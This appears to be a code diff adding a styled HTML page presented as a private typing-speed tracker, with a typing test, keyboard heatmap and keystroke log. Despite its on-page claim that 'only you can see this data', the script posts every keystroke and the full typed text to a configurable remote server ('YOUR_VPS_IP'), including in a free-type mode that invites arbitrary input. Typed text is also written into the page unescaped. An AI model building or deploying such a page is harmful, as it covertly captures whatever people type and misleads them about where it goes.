@@ -1,0 +1,727 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>KeyFlow — Personal Typing Tracker</title>
+<link href="https://fonts.googleapis.com/css2?family=Space+Mono:wght@400;700&family=Syne:wght@400;700;800&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #0a0a0f;
+    --surface: #12121a;
+    --border: #1e1e2e;
+    --accent: #00ffb3;
+    --accent2: #ff6b6b;
+    --accent3: #6b8cff;
+    --text: #e8e8f0;
+    --muted: #555570;
+    --glow: 0 0 20px rgba(0,255,179,0.3);
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Syne', sans-serif;
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* Animated background grid */
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background-image:
+      linear-gradient(rgba(0,255,179,0.03) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(0,255,179,0.03) 1px, transparent 1px);
+    background-size: 40px 40px;
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  .container {
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 40px 24px;
+    position: relative;
+    z-index: 1;
+  }
+
+  /* Header */
+  header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 48px;
+    animation: fadeDown 0.6s ease both;
+  }
+
+  .logo {
+    font-size: 1.5rem;
+    font-weight: 800;
+    letter-spacing: -0.02em;
+  }
+
+  .logo span { color: var(--accent); }
+
+  .status-pill {
+    font-family: 'Space Mono', monospace;
+    font-size: 0.7rem;
+    padding: 6px 14px;
+    border-radius: 100px;
+    border: 1px solid var(--accent);
+    color: var(--accent);
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .status-dot {
+    width: 6px; height: 6px;
+    border-radius: 50%;
+    background: var(--accent);
+    animation: pulse 1.5s infinite;
+  }
+
+  /* Hero */
+  .hero {
+    text-align: center;
+    margin-bottom: 40px;
+    animation: fadeUp 0.7s 0.1s ease both;
+  }
+
+  .hero h1 {
+    font-size: clamp(2.5rem, 6vw, 4rem);
+    font-weight: 800;
+    line-height: 1.05;
+    letter-spacing: -0.03em;
+    margin-bottom: 12px;
+  }
+
+  .hero h1 em {
+    font-style: normal;
+    color: var(--accent);
+    position: relative;
+  }
+
+  .hero p {
+    color: var(--muted);
+    font-size: 1rem;
+    font-family: 'Space Mono', monospace;
+  }
+
+  /* Stats bar */
+  .stats-bar {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 12px;
+    margin-bottom: 32px;
+    animation: fadeUp 0.7s 0.2s ease both;
+  }
+
+  .stat-card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 20px 16px;
+    text-align: center;
+    transition: border-color 0.3s, transform 0.2s;
+  }
+
+  .stat-card:hover {
+    border-color: var(--accent);
+    transform: translateY(-2px);
+  }
+
+  .stat-value {
+    font-family: 'Space Mono', monospace;
+    font-size: 2rem;
+    font-weight: 700;
+    color: var(--accent);
+    line-height: 1;
+    margin-bottom: 6px;
+    transition: all 0.3s;
+  }
+
+  .stat-value.highlight {
+    text-shadow: var(--glow);
+    transform: scale(1.1);
+  }
+
+  .stat-label {
+    font-size: 0.7rem;
+    color: var(--muted);
+    text-transform: uppercase;
+    letter-spacing: 0.1em;
+    font-family: 'Space Mono', monospace;
+  }
+
+  /* Typing area */
+  .typing-section {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 32px;
+    margin-bottom: 24px;
+    animation: fadeUp 0.7s 0.3s ease both;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .typing-section::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0; right: 0;
+    height: 2px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    opacity: 0;
+    transition: opacity 0.3s;
+  }
+
+  .typing-section.active::before { opacity: 1; }
+
+  .section-label {
+    font-family: 'Space Mono', monospace;
+    font-size: 0.7rem;
+    text-transform: uppercase;
+    letter-spacing: 0.15em;
+    color: var(--muted);
+    margin-bottom: 16px;
+  }
+
+  .prompt-text {
+    font-size: 1.1rem;
+    line-height: 1.8;
+    color: var(--muted);
+    margin-bottom: 20px;
+    font-family: 'Space Mono', monospace;
+    min-height: 60px;
+    user-select: none;
+  }
+
+  .prompt-text .typed { color: var(--accent); }
+  .prompt-text .current { color: var(--text); background: rgba(0,255,179,0.15); border-radius: 2px; }
+  .prompt-text .error { color: var(--accent2); background: rgba(255,107,107,0.15); border-radius: 2px; }
+  .prompt-text .remaining { color: var(--muted); }
+
+  #typeInput {
+    width: 100%;
+    background: rgba(255,255,255,0.03);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 16px 20px;
+    color: var(--text);
+    font-family: 'Space Mono', monospace;
+    font-size: 1rem;
+    resize: none;
+    height: 80px;
+    outline: none;
+    transition: border-color 0.2s, box-shadow 0.2s;
+  }
+
+  #typeInput:focus {
+    border-color: var(--accent);
+    box-shadow: 0 0 0 3px rgba(0,255,179,0.08);
+  }
+
+  /* Controls */
+  .controls {
+    display: flex;
+    gap: 12px;
+    margin-top: 16px;
+    flex-wrap: wrap;
+  }
+
+  .btn {
+    font-family: 'Space Mono', monospace;
+    font-size: 0.8rem;
+    padding: 10px 20px;
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    background: transparent;
+    color: var(--text);
+    cursor: pointer;
+    transition: all 0.2s;
+    text-transform: uppercase;
+    letter-spacing: 0.05em;
+  }
+
+  .btn:hover { border-color: var(--accent); color: var(--accent); }
+
+  .btn.primary {
+    background: var(--accent);
+    border-color: var(--accent);
+    color: var(--bg);
+    font-weight: 700;
+  }
+
+  .btn.primary:hover { box-shadow: var(--glow); transform: translateY(-1px); }
+
+  .btn.danger { border-color: var(--accent2); color: var(--accent2); }
+  .btn.danger:hover { background: rgba(255,107,107,0.1); }
+
+  /* Heatmap */
+  .heatmap-section {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 28px 32px;
+    margin-bottom: 24px;
+    animation: fadeUp 0.7s 0.4s ease both;
+  }
+
+  .section-title {
+    font-size: 0.85rem;
+    font-weight: 700;
+    text-transform: uppercase;
+    letter-spacing: 0.1em;
+    margin-bottom: 20px;
+    color: var(--text);
+    font-family: 'Space Mono', monospace;
+  }
+
+  .keyboard {
+    display: flex;
+    flex-direction: column;
+    gap: 6px;
+    align-items: center;
+  }
+
+  .key-row {
+    display: flex;
+    gap: 5px;
+  }
+
+  .key {
+    width: 36px;
+    height: 36px;
+    border-radius: 6px;
+    background: var(--border);
+    border: 1px solid rgba(255,255,255,0.05);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: 'Space Mono', monospace;
+    font-size: 0.65rem;
+    color: var(--muted);
+    transition: all 0.3s;
+    position: relative;
+    text-transform: uppercase;
+  }
+
+  .key.pressed {
+    animation: keyPress 0.15s ease;
+  }
+
+  .key-count {
+    position: absolute;
+    top: 2px; right: 3px;
+    font-size: 0.45rem;
+    color: var(--accent);
+    opacity: 0;
+  }
+
+  /* Log section */
+  .log-section {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 28px 32px;
+    animation: fadeUp 0.7s 0.5s ease both;
+  }
+
+  .log-header {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 16px;
+  }
+
+  .log-entries {
+    font-family: 'Space Mono', monospace;
+    font-size: 0.75rem;
+    color: var(--muted);
+    max-height: 160px;
+    overflow-y: auto;
+    display: flex;
+    flex-direction: column;
+    gap: 4px;
+  }
+
+  .log-entry {
+    display: flex;
+    gap: 12px;
+    padding: 6px 10px;
+    border-radius: 6px;
+    background: rgba(255,255,255,0.02);
+    animation: slideIn 0.2s ease;
+  }
+
+  .log-time { color: var(--accent3); min-width: 70px; }
+  .log-key { color: var(--text); min-width: 80px; }
+  .log-wpm { color: var(--accent); }
+
+  /* Progress bar */
+  .progress-bar {
+    height: 3px;
+    background: var(--border);
+    border-radius: 100px;
+    margin-bottom: 20px;
+    overflow: hidden;
+  }
+
+  .progress-fill {
+    height: 100%;
+    background: linear-gradient(90deg, var(--accent), var(--accent3));
+    border-radius: 100px;
+    width: 0%;
+    transition: width 0.3s ease;
+  }
+
+  /* Animations */
+  @keyframes fadeDown {
+    from { opacity: 0; transform: translateY(-16px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  @keyframes fadeUp {
+    from { opacity: 0; transform: translateY(16px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  @keyframes pulse {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.3; }
+  }
+
+  @keyframes keyPress {
+    0% { background: var(--border); }
+    50% { background: rgba(0,255,179,0.3); box-shadow: 0 0 10px rgba(0,255,179,0.4); }
+    100% { background: var(--border); }
+  }
+
+  @keyframes slideIn {
+    from { opacity: 0; transform: translateX(-8px); }
+    to { opacity: 1; transform: translateX(0); }
+  }
+
+  .log-entries::-webkit-scrollbar { width: 4px; }
+  .log-entries::-webkit-scrollbar-track { background: transparent; }
+  .log-entries::-webkit-scrollbar-thumb { background: var(--border); border-radius: 2px; }
+
+  @media (max-width: 600px) {
+    .stats-bar { grid-template-columns: repeat(2, 1fr); }
+    .key { width: 28px; height: 28px; font-size: 0.55rem; }
+    .key-row { gap: 3px; }
+  }
+</style>
+</head>
+<body>
+<div class="container">
+
+  <header>
+    <div class="logo">Key<span>Flow</span></div>
+    <div class="status-pill">
+      <div class="status-dot"></div>
+      <span id="statusText">Ready</span>
+    </div>
+  </header>
+
+  <div class="hero">
+    <h1>Track your <em>typing</em><br>in real time</h1>
+    <p>// personal keylogger — only you can see this data</p>
+  </div>
+
+  <!-- Stats -->
+  <div class="stats-bar">
+    <div class="stat-card">
+      <div class="stat-value" id="wpmStat">0</div>
+      <div class="stat-label">WPM</div>
+    </div>
+    <div class="stat-card">
+      <div class="stat-value" id="accuracyStat">100%</div>
+      <div class="stat-label">Accuracy</div>
+    </div>
+    <div class="stat-card">
+      <div class="stat-value" id="keysStat">0</div>
+      <div class="stat-label">Keystrokes</div>
+    </div>
+    <div class="stat-card">
+      <div class="stat-value" id="timeStat">0s</div>
+      <div class="stat-label">Time</div>
+    </div>
+  </div>
+
+  <!-- Typing Test -->
+  <div class="typing-section" id="typingSection">
+    <div class="section-label">// typing test</div>
+    <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+    <div class="prompt-text" id="promptDisplay"></div>
+    <textarea id="typeInput" placeholder="Start typing to begin the test..." spellcheck="false" autocomplete="off" autocorrect="off" autocapitalize="off"></textarea>
+    <div class="controls">
+      <button class="btn primary" onclick="newPrompt()">New Prompt</button>
+      <button class="btn" onclick="toggleFreeType()">Free Type Mode</button>
+      <button class="btn danger" onclick="resetAll()">Reset</button>
+    </div>
+  </div>
+
+  <!-- Keyboard Heatmap -->
+  <div class="heatmap-section">
+    <div class="section-title">// keyboard heatmap</div>
+    <div class="keyboard" id="keyboard"></div>
+  </div>
+
+  <!-- Log -->
+  <div class="log-section">
+    <div class="log-header">
+      <div class="section-title" style="margin:0">// keystroke log</div>
+      <button class="btn" style="padding:6px 12px;font-size:0.65rem" onclick="clearLog()">Clear</button>
+    </div>
+    <div class="log-entries" id="logEntries">
+      <div class="log-entry" style="color:var(--muted)">
+        <span>Waiting for input...</span>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<script>
+  // ⚙️ CONFIG — replace with your VPS IP or domain
+  const SERVER_URL = 'http://YOUR_VPS_IP:3000/log';
+
+  // State
+  let keyCount = 0;
+  let errorCount = 0;
+  let startTime = null;
+  let timerInterval = null;
+  let elapsed = 0;
+  let freeMode = false;
+  let keyCounts = {};
+  let logData = [];
+
+  async function sendToServer(payload) {
+    try {
+      await fetch(SERVER_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+    } catch (err) {
+      console.warn('Server not reachable:', err.message);
+    }
+  }
+
+  // Prompts
+  const prompts = [
+    "the quick brown fox jumps over the lazy dog near the riverbank",
+    "practice makes perfect when it comes to improving your typing speed",
+    "keyboard shortcuts can save hours of time over the course of a year",
+    "focus on accuracy first and speed will naturally follow with time",
+    "consistent daily practice is the best way to improve typing fluency"
+  ];
+
+  let currentPrompt = prompts[0];
+  let typedCorrect = "";
+
+  // Keyboard layout
+  const rows = [
+    ['q','w','e','r','t','y','u','i','o','p'],
+    ['a','s','d','f','g','h','j','k','l'],
+    ['z','x','c','v','b','n','m']
+  ];
+
+  function buildKeyboard() {
+    const kb = document.getElementById('keyboard');
+    rows.forEach(row => {
+      const rowEl = document.createElement('div');
+      rowEl.className = 'key-row';
+      row.forEach(k => {
+        const keyEl = document.createElement('div');
+        keyEl.className = 'key';
+        keyEl.id = 'key-' + k;
+        keyEl.innerHTML = k + '<span class="key-count" id="kc-' + k + '">0</span>';
+        rowEl.appendChild(keyEl);
+      });
+      kb.appendChild(rowEl);
+    });
+  }
+
+  function flashKey(k) {
+    const el = document.getElementById('key-' + k.toLowerCase());
+    if (!el) return;
+    el.classList.remove('pressed');
+    void el.offsetWidth;
+    el.classList.add('pressed');
+    keyCounts[k] = (keyCounts[k] || 0) + 1;
+    const countEl = document.getElementById('kc-' + k.toLowerCase());
+    if (countEl) {
+      countEl.textContent = keyCounts[k];
+      countEl.style.opacity = Math.min(keyCounts[k] / 5, 1);
+    }
+    // Color heat
+    const heat = Math.min(keyCounts[k] / 20, 1);
+    el.style.background = `rgba(0,255,179,${heat * 0.35})`;
+    el.style.color = heat > 0.3 ? 'var(--accent)' : 'var(--muted)';
+  }
+
+  function renderPrompt(typed) {
+    const display = document.getElementById('promptDisplay');
+    let html = '';
+    for (let i = 0; i < currentPrompt.length; i++) {
+      if (i < typed.length) {
+        const ok = typed[i] === currentPrompt[i];
+        html += `<span class="${ok ? 'typed' : 'error'}">${currentPrompt[i]}</span>`;
+      } else if (i === typed.length) {
+        html += `<span class="current">${currentPrompt[i]}</span>`;
+      } else {
+        html += `<span class="remaining">${currentPrompt[i]}</span>`;
+      }
+    }
+    display.innerHTML = html;
+    const progress = Math.min((typed.length / currentPrompt.length) * 100, 100);
+    document.getElementById('progressFill').style.width = progress + '%';
+  }
+
+  function updateStats() {
+    const wpm = elapsed > 0 ? Math.round((keyCount / 5) / (elapsed / 60)) : 0;
+    const accuracy = keyCount > 0 ? Math.round(((keyCount - errorCount) / keyCount) * 100) : 100;
+    animateStat('wpmStat', wpm);
+    document.getElementById('accuracyStat').textContent = accuracy + '%';
+    animateStat('keysStat', keyCount);
+    document.getElementById('timeStat').textContent = elapsed + 's';
+  }
+
+  function animateStat(id, val) {
+    const el = document.getElementById(id);
+    el.textContent = val;
+    el.classList.add('highlight');
+    setTimeout(() => el.classList.remove('highlight'), 300);
+  }
+
+  function addLog(key) {
+    const time = new Date().toLocaleTimeString('en-US', { hour12: false, hour: '2-digit', minute: '2-digit', second: '2-digit' });
+    const wpm = elapsed > 0 ? Math.round((keyCount / 5) / (elapsed / 60)) : 0;
+    const entries = document.getElementById('logEntries');
+    // Clear placeholder
+    if (entries.children.length === 1 && entries.children[0].children.length === 1) {
+      entries.innerHTML = '';
+    }
+    // Get full current text from the textarea
+    const fullText = document.getElementById('typeInput').value + (key.length === 1 ? key : '');
+    // Update existing single entry or create one
+    let entry = document.getElementById('liveLogEntry');
+    if (!entry) {
+      entry = document.createElement('div');
+      entry.className = 'log-entry';
+      entry.id = 'liveLogEntry';
+      entries.prepend(entry);
+    }
+    entry.innerHTML = `<span class="log-time">${time}</span><span class="log-key" style="flex:1;word-break:break-all;color:var(--text)">${fullText || '...'}</span><span class="log-wpm">${wpm} wpm</span>`;
+  }
+
+  // Input handler
+  document.getElementById('typeInput').addEventListener('keydown', (e) => {
+    document.getElementById('typingSection').classList.add('active');
+    if (!startTime) {
+      startTime = Date.now();
+      timerInterval = setInterval(() => {
+        elapsed = Math.round((Date.now() - startTime) / 1000);
+        updateStats();
+      }, 500);
+      document.getElementById('statusText').textContent = 'Tracking';
+    }
+
+    const key = e.key;
+    if (key.length === 1) flashKey(key.toLowerCase());
+    keyCount++;
+
+    if (!freeMode) {
+      const val = e.target.value + (key.length === 1 ? key : '');
+      const typed = val;
+      let errors = 0;
+      for (let i = 0; i < typed.length && i < currentPrompt.length; i++) {
+        if (typed[i] !== currentPrompt[i]) errors++;
+      }
+      errorCount = errors;
+      setTimeout(() => renderPrompt(e.target.value + (key.length === 1 ? key : '')), 0);
+      if (typed.length >= currentPrompt.length) {
+        setTimeout(() => {
+          document.getElementById('statusText').textContent = '✓ Complete!';
+          e.target.style.borderColor = 'var(--accent)';
+        }, 50);
+      }
+    }
+
+    addLog(key);
+    updateStats();
+
+    // Send to server
+    const fullText = document.getElementById('typeInput').value + (key.length === 1 ? key : '');
+    const wpm = elapsed > 0 ? Math.round((keyCount / 5) / (elapsed / 60)) : 0;
+    sendToServer({
+      timestamp: new Date().toISOString(),
+      key: key,
+      fullText: fullText,
+      wpm: wpm,
+      keyCount: keyCount,
+      elapsed: elapsed
+    });
+  });
+
+  function newPrompt() {
+    currentPrompt = prompts[Math.floor(Math.random() * prompts.length)];
+    document.getElementById('typeInput').value = '';
+    document.getElementById('typeInput').style.borderColor = '';
+    renderPrompt('');
+    resetStats();
+    freeMode = false;
+  }
+
+  function toggleFreeType() {
+    freeMode = !freeMode;
+    document.getElementById('promptDisplay').innerHTML = freeMode
+      ? '<span style="color:var(--accent3)">Free type mode — type anything you want</span>'
+      : '';
+    if (!freeMode) renderPrompt(document.getElementById('typeInput').value);
+  }
+
+  function resetStats() {
+    keyCount = 0; errorCount = 0; startTime = null; elapsed = 0;
+    clearInterval(timerInterval);
+    document.getElementById('wpmStat').textContent = '0';
+    document.getElementById('accuracyStat').textContent = '100%';
+    document.getElementById('keysStat').textContent = '0';
+    document.getElementById('timeStat').textContent = '0s';
+    document.getElementById('progressFill').style.width = '0%';
+    document.getElementById('statusText').textContent = 'Ready';
+    document.getElementById('typingSection').classList.remove('active');
+  }
+
+  function resetAll() {
+    resetStats();
+    document.getElementById('typeInput').value = '';
+    document.getElementById('typeInput').style.borderColor = '';
+    keyCounts = {};
+    rows.flat().forEach(k => {
+      const el = document.getElementById('key-' + k);
+      const kc = document.getElementById('kc-' + k);
+      if (el) { el.style.background = ''; el.style.color = ''; }
+      if (kc) { kc.textContent = '0'; kc.style.opacity = 0; }
+    });
+    renderPrompt('');
+    clearLog();
+  }
+
+  function clearLog() {
+    document.getElementById('logEntries').innerHTML = '<div class="log-entry" style="color:var(--muted)"><span>Waiting for input...</span></div>';
+  }
+
+  // Init
+  buildKeyboard();
+  renderPrompt('');
+</script>
+</body>
+</html>
